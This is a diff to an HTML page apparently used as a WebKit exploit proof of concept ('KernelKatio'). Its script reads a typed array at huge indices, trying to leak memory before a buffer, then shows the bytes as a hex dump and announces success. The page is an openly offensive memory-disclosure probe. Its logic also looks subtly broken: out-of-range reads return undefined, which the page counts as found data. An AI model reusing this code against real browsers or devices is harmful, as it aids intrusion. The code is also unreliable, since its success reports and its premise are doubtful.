@@ -3,22 +3,25 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit v6.4 (Leak)</title>
+    <title>KernelKatio WebKit Exploit v6.5 (Hex Leak)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
         #log { border: 1px solid #00ff00; padding: 10px; min-height: 300px; white-space: pre-wrap; font-size: 12px; }
+        #hexdump { color: #0ff; font-size: 14px; margin-top: 10px; border: 1px dashed #0ff; padding: 5px; word-break: break-all; user-select: all; }
         .highlight { color: #f00; font-weight: bold; }
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.4</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.5</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
+    <div id="hexdump"></div>
 
     <script>
         const logBox = document.getElementById("log");
         const statusEl = document.getElementById("status");
+        const hexdumpBox = document.getElementById("hexdump");
 
         function uiLog(text, highlight = false) {
             const time = new Date().toLocaleTimeString("en-US");
@@ -37,60 +40,48 @@
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- BACKWARD LEAK TEST v6.4 (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- BACKWARD HEX LEAK v6.5 (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                // 1. Wir allokieren den Buffer und erstellen die Views
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView32 = new Uint32Array(vulnBuffer);
-                let vulnView8 = new Uint8Array(vulnBuffer);
                 
-                uiLog("Buffer allocated. Reading backwards...");
+                uiLog("Buffer allocated. Reading 64 bytes backwards...");
 
-                // 2. Der Backward Read
-                // 0xFFFFFFFF auf einem Uint32Array entspricht -1 Element = -4 Bytes.
-                // Wir lesen die 8 Elemente (32 Bytes) VOR dem Buffer aus.
-                
-                let leak32 = [];
                 let leakHex = "";
+                let nonZeroFound = false;
                 
-                for (let i = 1; i <= 8; i++) {
-                    let index = 0xFFFFFFFF - (i - 1); // 0xFFFFFFFF, 0xFFFFFFFE, etc.
+                // Lese 16 x 32-Bit Wörter (64 Bytes) rückwärts
+                for (let i = 1; i <= 16; i++) {
+                    let index = 0xFFFFFFFF - (i - 1); 
                     try {
                         let val = vulnView32[index];
-                        // In Hex umwandeln und auffüllen
+                        if (val !== 0) nonZeroFound = true;
+                        
                         let hexStr = (val >>> 0).toString(16).padStart(8, '0');
-                        leak32.push(hexStr);
+                        // Formatierung: Alle 4 Wörter ein Zeilenumbruch für bessere Lesbarkeit
                         leakHex += "0x" + hexStr + " ";
+                        if (i % 4 === 0) leakHex += "\n";
                     } catch (e) {
-                        uiLog(`Read at index 0x${index.toString(16)} failed: ${e.message}`, true);
+                        leakHex += "[ERR] ";
                     }
                 }
 
-                uiLog(`Leaked 32 bytes BEFORE buffer:`, true);
-                uiLog(leakHex, true);
+                uiLog(`Data BEFORE buffer:`, true);
+                hexdumpBox.textContent = leakHex;
 
-                // 3. Analyse: Suchen wir nach Heap-Pointern (beginnen mit 0x7f...)
-                let foundPointer = false;
-                for (let i = 0; i < leak32.length; i++) {
-                    let hex = leak32[i];
-                    if (hex.startsWith("7f") || hex.startsWith("0000")) {
-                        foundPointer = true;
-                    }
-                }
-
-                if (foundPointer) {
-                    uiLog(`!!! [HEAP POINTER LEAKED] !!!`, true);
-                    statusEl.textContent = `Status: EXPLOIT SUCCESS! Leaked pointer.`;
+                if (nonZeroFound) {
+                    uiLog(`!!! [NON-ZERO DATA FOUND] !!!`, true);
+                    statusEl.textContent = `Status: Success! Found non-zero data.`;
                 } else {
-                    uiLog("No obvious pointer found in the leaked bytes.", false);
-                    statusEl.textContent = `Status: Failed at size ${TARGET_SIZE} (No pointer).`;
+                    uiLog("All zeros. Memory before buffer is empty on this device.", false);
+                    statusEl.textContent = `Status: Empty memory.`;
                 }
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
                 uiLog(`CRITICAL ERROR: ${errMsg}`, true);
-                statusEl.textContent = `Status: EXPLOIT FAILED at size ${TARGET_SIZE} (${errMsg})`;
+                statusEl.textContent = `Status: EXPLOIT FAILED (${errMsg})`;
             }
         }
     </script>
